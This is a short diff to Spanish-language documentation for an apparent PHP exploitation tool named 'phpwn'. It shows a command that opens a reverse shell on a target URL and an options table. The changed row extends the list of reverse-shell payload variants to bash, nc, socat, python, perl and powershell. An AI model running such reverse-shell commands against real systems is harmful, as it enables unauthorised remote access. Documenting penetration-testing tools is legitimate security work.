@@ -127,7 +127,7 @@ phpwn revshell https://objetivo/ --payload nc-mkfifo --wait 10
 | `--lhost IP` | Dirección de retorno (por defecto se autodetecta) |
 | `--lport N` | Puerto de retorno (por defecto 4444) |
 | `--laddr IP` | Interfaz local donde escuchar (por defecto 0.0.0.0) |
-| `--payload NAME` | Fuerza una variante: `bash`, `nc-mkfifo`, `nc -e`, `python3`, `sh`, `powershell` |
+| `--payload NAME` | Fuerza una variante: `bash`, `sh`, `php`, `nc-mkfifo`, `nc -e`, `busybox-nc`, `socat`, `python3`, `python`, `perl` (y `powershell` en Windows) |
 | `--wait SEC` | Espera por variante (por defecto 6) |
 
 En un objetivo Windows la variante `powershell` va primero. La sesión es
